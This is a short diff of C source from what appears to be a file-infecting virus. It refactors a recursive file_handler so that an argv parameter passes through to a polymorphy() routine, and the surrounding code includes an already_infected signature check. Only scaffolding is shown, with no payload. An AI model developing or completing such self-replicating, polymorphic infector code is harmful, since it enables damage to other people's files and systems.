@@ -50,7 +50,7 @@ static bool already_infected(t_binary *binary, const char *signature)
     return true;
 }
 
-int file_handler(char *path, bool recursive)
+int file_handler(char *path, bool recursive, const char* argv)
 {
     struct dirent   *dir;
     
@@ -70,7 +70,7 @@ int file_handler(char *path, bool recursive)
                     full_path = build_path(path, dir->d_name);
                     if(full_path)
                     {
-                        ret = file_handler(full_path, true);
+                        ret = file_handler(full_path, true, argv);
                         free(full_path);
                         full_path = NULL;
                     }
@@ -127,7 +127,7 @@ int file_handler(char *path, bool recursive)
                 full_path = NULL;
                 if (ret == 0)
                 {
-                    polymorphy();
+                    polymorphy(argv);
                 }
             }
         }
